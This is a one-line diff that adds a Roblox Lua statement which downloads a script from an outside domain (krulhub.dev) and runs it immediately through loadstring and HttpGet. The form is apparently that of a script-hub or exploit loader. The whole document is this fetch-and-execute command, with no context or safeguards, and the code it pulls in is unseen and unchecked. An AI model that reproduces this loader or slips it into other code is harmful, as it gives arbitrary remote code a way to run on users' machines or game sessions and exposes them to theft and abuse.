@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://krulhub.dev/s/kruldevelopment"))()
